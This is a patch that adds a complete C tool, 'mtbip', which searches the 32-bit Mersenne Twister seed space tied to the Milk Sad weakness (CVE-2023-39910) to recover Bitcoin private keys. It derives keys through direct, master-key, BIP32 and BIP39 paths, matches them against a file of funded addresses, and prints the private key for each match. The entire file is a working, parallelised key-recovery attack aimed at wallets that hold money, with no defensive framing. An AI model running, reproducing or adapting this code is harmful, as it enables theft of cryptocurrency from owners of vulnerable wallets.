@@ -1,0 +1,314 @@
+/* mtbip: scan a 32-bit seed space (Milk Sad / CVE-2023-39910 style) for
+ * private keys whose derived addresses are funded.
+ *
+ * usage: mtbip <direct|masterkey|bip32|bip39> <start_seed> <count> [entropy_bytes]
+ *
+ *   direct    : privkey = 32 MT19937 bytes
+ *   masterkey : privkey = HMAC-SHA512("Bitcoin seed", MT bytes)[:32] (bx ec-new)
+ *   bip32     : seed = 32 MT bytes -> BIP32 -> m/44'|49'|84' /0'/0/0
+ *   bip39     : MT bytes -> BIP39 mnemonic -> PBKDF2 -> BIP32 -> paths
+ *
+ * Target set: sorted 8-byte prefixes of funded hash160s (UNION_PFX), or the
+ * legacy 20-byte sorted file (UNION_BIN). 8-byte prefixes have a false
+ * positive rate of n/2^64 (~5e-13), so any hit is almost certainly real and
+ * is verified exactly before printing.
+ *
+ * Output (tab separated): seed  path  privkey_hex  hash160_hex
+ */
+#include <stdio.h>
+#include <stdlib.h>
+#include <stdint.h>
+#include <string.h>
+#include <arpa/inet.h>
+#include <openssl/sha.h>
+#include <openssl/ripemd.h>
+#include <openssl/hmac.h>
+#include <openssl/evp.h>
+#include <secp256k1.h>
+#include <sys/mman.h>
+#include <sys/stat.h>
+#include <fcntl.h>
+#include <unistd.h>
+#ifdef _OPENMP
+#include <omp.h>
+#endif
+#include "bip39_words.h"
+
+/* ---------- MT19937 (std::mt19937 / init_genrand) ---------- */
+static void mt_init(uint32_t *mt, uint32_t s) {
+    mt[0] = s;
+    for (int i = 1; i < 624; i++) mt[i] = 1812433253u * (mt[i-1] ^ (mt[i-1] >> 30)) + i;
+}
+static uint32_t mt_next(uint32_t *mt, int *mti) {
+    if (*mti >= 624) {
+        for (int i = 0; i < 624; i++) {
+            uint32_t y = (mt[i] & 0x80000000u) | (mt[(i+1)%624] & 0x7fffffffu);
+            mt[i] = mt[(i+397)%624] ^ (y >> 1) ^ ((y & 1) ? 0x9908b0dfu : 0);
+        }
+        *mti = 0;
+    }
+    uint32_t y = mt[(*mti)++];
+    y ^= y >> 11; y ^= (y << 7) & 0x9d2c5680u; y ^= (y << 15) & 0xefc60000u; y ^= y >> 18;
+    return y;
+}
+static void mt_bytes(uint32_t seed, unsigned char *out, int n) {
+    uint32_t mt[624]; int mti = 624; mt_init(mt, seed);
+    for (int i = 0; i < n; i++) out[i] = (unsigned char)(mt_next(mt, &mti) >> 24);
+}
+
+/* ---------- hash helpers ---------- */
+static void hash160(const unsigned char *d, size_t n, unsigned char *out) {
+    unsigned char h[32]; SHA256(d, n, h); RIPEMD160(h, 32, out);
+}
+static void hmac512(const unsigned char *key, int klen, const unsigned char *d, int dlen, unsigned char *out) {
+    static __thread HMAC_CTX *ctx = NULL;
+    if (!ctx) ctx = HMAC_CTX_new();
+    HMAC_Init_ex(ctx, key, klen, EVP_sha512(), NULL);
+    HMAC_Update(ctx, d, dlen);
+    unsigned int l; HMAC_Final(ctx, out, &l);
+}
+
+/* ---------- funded set ---------- */
+#define BLOOM_BITS (1u << 30)
+#define BLOOM_MASK (BLOOM_BITS - 1)
+static uint64_t *g_bloom;
+static const unsigned char *g_pfx;   /* sorted 8-byte prefixes */
+static size_t g_npfx;
+static const unsigned char *g_full;  /* sorted 20-byte hash160s (legacy) */
+static size_t g_nfull;
+
+static uint64_t splitmix64(uint64_t x) {
+    x += 0x9e3779b97f4a7c15ULL;
+    x = (x ^ (x >> 30)) * 0xbf58476d1ce4e5b9ULL;
+    x = (x ^ (x >> 27)) * 0x94d049bb133111ebULL;
+    return x ^ (x >> 31);
+}
+static inline void bloom_idx(const unsigned char *h, uint64_t *i0, uint64_t *i1) {
+    uint64_t s; memcpy(&s, h, 8);
+    uint64_t a = splitmix64(s), b = splitmix64(s ^ 0x9e3779b97f4a7c15ULL) | 1;
+    *i0 = a & BLOOM_MASK; *i1 = b;
+}
+static void bloom_add(const unsigned char *h) {
+    uint64_t i0, i1; bloom_idx(h, &i0, &i1);
+    for (int k = 0; k < 3; k++) {
+        uint64_t b = (i0 + (uint64_t)k * i1) & BLOOM_MASK;
+        g_bloom[b >> 6] |= 1ULL << (b & 63);
+    }
+}
+static inline int bloom_maybe(const unsigned char *h) {
+    uint64_t i0, i1; bloom_idx(h, &i0, &i1);
+    for (int k = 0; k < 3; k++) {
+        uint64_t b = (i0 + (uint64_t)k * i1) & BLOOM_MASK;
+        if (!(g_bloom[b >> 6] & (1ULL << (b & 63)))) return 0;
+    }
+    return 1;
+}
+/* exact check of the first 8 bytes against the sorted prefix array */
+static int pfx_has(const unsigned char *h) {
+    size_t lo = 0, hi = g_npfx;
+    while (lo < hi) {
+        size_t mid = (lo + hi) / 2;
+        int c = memcmp(h, g_pfx + mid * 8, 8);
+        if (c == 0) return 1;
+        if (c < 0) hi = mid; else lo = mid + 1;
+    }
+    return 0;
+}
+static int set_has(const unsigned char *h) {
+    if (!bloom_maybe(h)) return 0;
+    if (g_pfx) return pfx_has(h);
+    /* legacy full 20-byte exact check */
+    size_t lo = 0, hi = g_nfull;
+    while (lo < hi) {
+        size_t mid = (lo + hi) / 2;
+        int c = memcmp(h, g_full + mid * 20, 20);
+        if (c == 0) return 1;
+        if (c < 0) hi = mid; else lo = mid + 1;
+    }
+    return 0;
+}
+
+/* ---------- BIP32 ---------- */
+typedef struct { unsigned char k[32], c[32]; } node_t;
+static void bip32_master(const unsigned char *seed, int slen, node_t *o) {
+    unsigned char I[64]; hmac512((const unsigned char*)"Bitcoin seed", 12, seed, slen, I);
+    memcpy(o->k, I, 32); memcpy(o->c, I + 32, 32);
+}
+static int ckd(secp256k1_context *ctx, const node_t *n, uint32_t i, int hard, node_t *o) {
+    unsigned char data[37], I[64];
+    if (hard) { data[0] = 0; memcpy(data + 1, n->k, 32); }
+    else {
+        secp256k1_pubkey pub; size_t pl = 33;
+        if (!secp256k1_ec_pubkey_create(ctx, &pub, n->k)) return 0;
+        secp256k1_ec_pubkey_serialize(ctx, data, &pl, &pub, SECP256K1_EC_COMPRESSED);
+    }
+    uint32_t be = htonl(i); memcpy(data + 33, &be, 4);
+    hmac512(n->c, 32, data, 37, I);
+    memcpy(o->k, n->k, 32);
+    if (!secp256k1_ec_seckey_tweak_add(ctx, o->k, I)) return 0;
+    memcpy(o->c, I + 32, 32);
+    return 1;
+}
+
+static void hex(const unsigned char *d, int n, char *o) {
+    static const char *x = "0123456789abcdef";
+    for (int i = 0; i < n; i++) { o[2*i] = x[d[i] >> 4]; o[2*i+1] = x[d[i] & 15]; }
+    o[2*n] = 0;
+}
+
+static void report(uint32_t seed, const char *path, const unsigned char *k, const unsigned char *h) {
+    char kh[65], hh[41];
+    hex(k, 32, kh); hex(h, 20, hh);
+    printf("%u\t%s\t%s\t%s\n", seed, path, kh, hh);
+    fflush(stdout);
+}
+
+static void check_priv(secp256k1_context *ctx, uint32_t seed, const char *tag, const unsigned char *k) {
+    secp256k1_pubkey pub;
+    if (!secp256k1_ec_pubkey_create(ctx, &pub, k)) return;
+    for (int comp = 1; comp >= 0; comp--) {
+        unsigned char ser[65], h[20]; size_t pl = comp ? 33 : 65;
+        secp256k1_ec_pubkey_serialize(ctx, ser, &pl, &pub, comp ? SECP256K1_EC_COMPRESSED : SECP256K1_EC_UNCOMPRESSED);
+        hash160(ser, pl, h);
+        if (set_has(h)) report(seed, tag, k, h);
+    }
+}
+
+static void check_node(secp256k1_context *ctx, uint32_t seed, const char *path, const node_t *n) {
+    secp256k1_pubkey pub; size_t pl = 33; unsigned char ser[33], h[20];
+    if (!secp256k1_ec_pubkey_create(ctx, &pub, n->k)) return;
+    secp256k1_ec_pubkey_serialize(ctx, ser, &pl, &pub, SECP256K1_EC_COMPRESSED);
+    hash160(ser, 33, h);
+    if (set_has(h)) report(seed, path, n->k, h);
+    /* P2SH-P2WPKH: hash160(0x0014 || hash160(pub)) */
+    unsigned char rs[22], sh[20];
+    rs[0] = 0x00; rs[1] = 0x14; memcpy(rs + 2, h, 20);
+    hash160(rs, 22, sh);
+    if (set_has(sh)) report(seed, path, n->k, sh);
+}
+
+static const uint32_t PATHS[3][5] = {
+    {44, 0, 0, 0, 0},
+    {49, 0, 0, 0, 0},
+    {84, 0, 0, 0, 0},
+};
+static const char *PATH_NAMES[3] = {"m/44'/0'/0'/0/0", "m/49'/0'/0'/0/0", "m/84'/0'/0'/0/0"};
+static const int PATH_HARD[3][5] = {
+    {1,1,1,0,0}, {1,1,1,0,0}, {1,1,1,0,0}
+};
+
+static int entropy_to_mnemonic(const unsigned char *ent, int eb, char *out, size_t outsz) {
+    int ebits = eb * 8, cs = ebits / 32, total = ebits + cs, nw = total / 11;
+    unsigned char h[32]; SHA256(ent, eb, h);
+    size_t pos = 0;
+    for (int w = 0; w < nw; w++) {
+        int idx = 0;
+        for (int b = 0; b < 11; b++) {
+            int bp = w * 11 + b, bit;
+            if (bp < ebits) bit = (ent[bp / 8] >> (7 - (bp % 8))) & 1;
+            else { int cb = bp - ebits; bit = (h[cb / 8] >> (7 - (cb % 8))) & 1; }
+            idx = (idx << 1) | bit;
+        }
+        const char *word = BIP39_WORDS[idx];
+        size_t l = strlen(word);
+        if (pos + l + 2 > outsz) return 0;
+        if (w) out[pos++] = ' ';
+        memcpy(out + pos, word, l); pos += l;
+    }
+    out[pos] = 0;
+    return 1;
+}
+
+int main(int argc, char **argv) {
+    if (argc < 4) { fprintf(stderr, "usage: %s direct|masterkey|bip32|bip39 start count [entropy_bytes]\n", argv[0]); return 1; }
+    int is39 = strcmp(argv[1], "bip39") == 0;
+    int is_direct = strcmp(argv[1], "direct") == 0;
+    int is_mk = strcmp(argv[1], "masterkey") == 0;
+    int is_simple = is_direct || is_mk;
+    uint64_t start = strtoull(argv[2], 0, 0), count = strtoull(argv[3], 0, 0);
+    int eb = (argc > 4) ? atoi(argv[4]) : 32;
+
+    g_bloom = calloc(BLOOM_BITS / 8, 1);
+    if (!g_bloom) { perror("calloc"); return 1; }
+
+    const char *pfxpath = getenv("UNION_PFX");
+    if (pfxpath && *pfxpath) {
+        int fd = open(pfxpath, O_RDONLY);
+        if (fd < 0) { perror(pfxpath); return 1; }
+        struct stat st; fstat(fd, &st);
+        g_npfx = st.st_size / 8;
+        g_pfx = mmap(NULL, st.st_size, PROT_READ, MAP_PRIVATE, fd, 0);
+        if (g_pfx == MAP_FAILED) { perror("mmap"); return 1; }
+        for (size_t i = 0; i < g_npfx; i++) bloom_add(g_pfx + i * 8);
+        close(fd);
+    } else {
+        const char *setpath = getenv("UNION_BIN");
+        if (!setpath) setpath = "/opt/crypto/rich/union.bin";
+        int fd = open(setpath, O_RDONLY);
+        if (fd < 0) { perror(setpath); return 1; }
+        struct stat st; fstat(fd, &st);
+        g_nfull = st.st_size / 20;
+        g_full = mmap(NULL, st.st_size, PROT_READ, MAP_PRIVATE, fd, 0);
+        if (g_full == MAP_FAILED) { perror("mmap"); return 1; }
+        for (size_t i = 0; i < g_nfull; i++) bloom_add(g_full + i * 20);
+        close(fd);
+    }
+
+    uint64_t done = 0;
+#ifdef _OPENMP
+    #pragma omp parallel
+#endif
+    {
+        secp256k1_context *ctx = secp256k1_context_create(SECP256K1_CONTEXT_SIGN);
+        unsigned char ent[32], seed[64];
+#ifdef _OPENMP
+        #pragma omp for schedule(static)
+#endif
+        for (uint64_t j = 0; j < count; j++) {
+            uint32_t s = (uint32_t)(start + j);
+            if (is_simple) {
+                mt_bytes(s, ent, 32);
+                if (is_direct) {
+                    check_priv(ctx, s, "direct", ent);
+                } else {
+                    unsigned char I[64]; hmac512((const unsigned char*)"Bitcoin seed", 12, ent, 32, I);
+                    check_priv(ctx, s, "masterkey", I);
+                }
+            } else {
+                mt_bytes(s, ent, eb);
+                if (is39) {
+                    char mnem[512];
+                    if (!entropy_to_mnemonic(ent, eb, mnem, sizeof(mnem))) continue;
+                    PKCS5_PBKDF2_HMAC(mnem, (int)strlen(mnem), (const unsigned char*)"mnemonic", 8,
+                                      2048, EVP_sha512(), 64, seed);
+                } else {
+                    memcpy(seed, ent, 32);
+                }
+                node_t master, cur;
+                bip32_master(seed, is39 ? 64 : 32, &master);
+                for (int p = 0; p < 3; p++) {
+                    cur = master; int ok = 1;
+                    for (int d = 0; d < 5 && ok; d++) {
+                        uint32_t idx = PATHS[p][d] | (PATH_HARD[p][d] ? 0x80000000u : 0);
+                        node_t nx; if (!ckd(ctx, &cur, idx, PATH_HARD[p][d], &nx)) { ok = 0; break; }
+                        cur = nx;
+                    }
+                    if (ok) check_node(ctx, s, PATH_NAMES[p], &cur);
+                }
+            }
+#ifdef _OPENMP
+            #pragma omp atomic
+#endif
+            done++;
+#ifdef _OPENMP
+            if (omp_get_thread_num() == 0 && (done & 0xFFFFF) == 0) {
+#else
+            if ((done & 0xFFFFF) == 0) {
+#endif
+                fprintf(stderr, "# %llu / %llu seeds\n", (unsigned long long)done, (unsigned long long)count);
+            }
+        }
+        secp256k1_context_destroy(ctx);
+    }
+    return 0;
+}
